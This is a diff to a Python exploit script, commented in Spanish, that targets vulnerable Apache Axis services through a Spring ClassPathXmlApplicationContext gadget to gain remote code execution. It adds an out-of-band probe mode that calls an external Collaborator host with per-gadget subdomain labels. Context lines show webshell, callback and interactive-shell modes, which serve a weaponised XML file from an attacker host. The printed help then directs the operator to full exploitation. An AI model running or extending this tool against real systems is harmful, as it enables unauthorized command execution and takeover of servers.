@@ -33,7 +33,7 @@ por el objetivo (p. ej. tu VPS).
 import argparse, html, http.server, re, shlex, socket, ssl, sys, threading, time
 import urllib.error, urllib.request
 from pathlib import Path
-from urllib.parse import urlsplit
+from urllib.parse import urlsplit, urlunsplit
 
 GADGETS = [
     "org.springframework.context.support.ClassPathXmlApplicationContext",
@@ -272,11 +272,47 @@ def run_command(ctx, cmd, seq):
     return False, "sin callback (¿egress bloqueado hacia --self-host, sin gadget, o parcheado?)"
 
 
+def label_probe_url(base, label, path_name):
+    """Inserta `label` como subdominio mas a la izquierda y añade el path del XML:
+    https://x.oastify.com -> https://g0.x.oastify.com/probe-<token>.xml. Asi cada gadget
+    deja una etiqueta DNS distinta en Collaborator y sabes cual disparo."""
+    s = urlsplit(base if "://" in base else "http://" + base)
+    host = s.hostname or ""
+    port = f":{s.port}" if s.port else ""
+    base_path = s.path.rstrip("/")
+    return urlunsplit((s.scheme or "http", f"{label}.{host}{port}", f"{base_path}/{path_name}", "", ""))
+
+
+def oob_detect(opener, url, gadgets, probe_url, cookie, timeout, token, out):
+    """Deteccion OOB: apunta el <data> a un host externo que registra peticiones (Burp
+    Collaborator, interactsh...). No autoconfirma: Collaborator devuelve una respuesta fija,
+    no tu XML de Spring, asi que el objetivo no instancia nada -> NO se ejecuta ningun comando.
+    El operador mira el panel de Collaborator; un hit DNS/HTTP con etiqueta gN prueba que ese
+    gadget existe y que hay egress sin auth (primitiva + gadget confirmados)."""
+    print("[*] Modo deteccion OOB (--probe-url): no se ejecuta ningun comando.")
+    print("    Sondas enviadas (mira las interacciones DNS/HTTP en tu Collaborator):\n")
+    for i, g in enumerate(gadgets):
+        label = f"g{i}"
+        du = label_probe_url(probe_url, label, f"probe-{token}.xml")
+        code, text, _, body = send_fault(opener, url, du, g, cookie, timeout)
+        (out / f"gadget-probe-{label}.txt").write_text(
+            f"GADGET {g}\nDATA-URL {du}\n{body}\n\n== {code} ==\n{text}", encoding="utf-8")
+        print(f"    [{label}] {g.rsplit('.', 1)[1]:30s} -> {du}")
+    print("\n    Si en Collaborator ves un hit con etiqueta gN, ESE gadget existe y hay egress")
+    print("    sin autenticar. Para explotar luego, con host propio que sirva el XML armado:")
+    print("      ... --gadget <clase de gN> --self-host IP:PUERTO [--mode webshell|callback]\n")
+    print(f"Evidencias: {out.resolve()}")
+
+
 def main():
     ap = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
     ap.add_argument("url", help="servicio Axis vulnerable, p. ej. https://host/01disd/services/Version")
-    ap.add_argument("--self-host", required=True, metavar="IP:PUERTO",
+    ap.add_argument("--self-host", metavar="IP:PUERTO",
                     help="IP:puerto TUYO alcanzable por el objetivo (sirve el XML; recibe el callback)")
+    ap.add_argument("--probe-url", metavar="URL",
+                    help="[deteccion OOB] URL base de un host que registra peticiones (p.ej. Burp "
+                         "Collaborator https://xxx.oastify.com). Envia una sonda por gadget y termina; "
+                         "confirmas el hit en el panel de Collaborator. No ejecuta ningun comando")
     ap.add_argument("--mode", choices=["auto", "webshell", "callback", "time"], default="auto")
     ap.add_argument("--shell", action="store_true", help="bucle semi-interactivo (webshell/callback)")
     ap.add_argument("--cmd", help="un comando. Por defecto: prueba benigna (id/whoami + uname)")
@@ -298,11 +334,15 @@ def main():
 
     if urlsplit(a.url).scheme not in ("http", "https"):
         sys.exit("La URL debe empezar por http:// o https://")
-    try:
-        host, port = a.self_host.rsplit(":", 1)
-        port = int(port)
-    except ValueError:
-        sys.exit("--self-host debe ser IP:PUERTO")
+    if not a.self_host and not a.probe_url:
+        sys.exit("--self-host es obligatorio (salvo deteccion OOB con --probe-url)")
+    host = port = None
+    if a.self_host:
+        try:
+            host, port = a.self_host.rsplit(":", 1)
+            port = int(port)
+        except ValueError:
+            sys.exit("--self-host debe ser IP:PUERTO")
 
     mode = a.mode
     if mode == "auto":
@@ -316,6 +356,12 @@ def main():
     out = Path(a.out or f"evidencias_rce_{urlsplit(a.url).hostname}_{time.strftime('%Y%m%d_%H%M%S')}")
     out.mkdir(parents=True, exist_ok=True)
     Listener.outdir = out
+
+    if a.probe_url:
+        opener = make_opener(a.proxy)
+        gadgets = [a.gadget] if a.gadget else GADGETS
+        oob_detect(opener, a.url, gadgets, a.probe_url, a.cookie, a.timeout, token, out)
+        return
 
     httpd = http.server.ThreadingHTTPServer((a.bind, port), Listener)
     threading.Thread(target=httpd.serve_forever, daemon=True).start()
